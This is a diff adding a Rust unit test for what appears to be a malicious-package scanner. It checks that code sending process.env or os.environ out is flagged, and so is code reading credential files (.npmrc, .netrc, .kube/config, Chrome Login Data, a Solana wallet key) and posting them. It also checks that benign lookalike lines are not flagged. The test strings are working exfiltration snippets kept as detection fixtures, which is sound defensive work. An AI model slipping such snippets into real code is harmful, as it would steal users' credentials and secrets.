@@ -260,3 +260,26 @@ fn the_ssh_folder_is_found_however_it_is_written() {
         assert_eq!(txt(&format!("{t}\nfetch(u)")), vec!["install-credential-egress"], "{t}");
     }
 }
+
+#[test]
+fn stolen_environment_and_logins_are_found() {
+    for t in [
+        "const d = JSON.stringify(process.env);\nhttps.request(o).end(d);",
+        "fetch(u, {method: 'POST', body: JSON.stringify({e: process.env, h: os.hostname()})})",
+        "import json, os\nrequests.post(u, data=json.dumps(dict(os.environ)))",
+    ] {
+        assert_eq!(txt(t), vec!["install-env-egress"], "{t}");
+    }
+    for f in [".npmrc", ".netrc", ".kube/config", "Library/Application Support/Google/Chrome/Default/Login Data", ".config/solana/id.json"] {
+        assert_eq!(txt(&format!("const d = fs.readFileSync(home + '/{f}');\nfetch(u, {{body: d}})")), vec!["install-credential-egress"], "{f}");
+    }
+    for t in [
+        "const p = process.env.HTTPS_PROXY;\nhttps.get(u, {agent: p}, save);",
+        "log(JSON.stringify(process.env.npm_config_user_agent));\nhttps.get(u, save);",
+        "https.get(u, save);\nspawnSync('make', {env: {...process.env, CC: 'clang'}});",
+        "const p = 'com.x.engUtils.netrc';\nfetch(u);",
+        "const p = home + '/id_rsa.pub';\nfetch(u);",
+    ] {
+        assert!(txt(t).is_empty(), "{t}: {:?}", txt(t));
+    }
+}
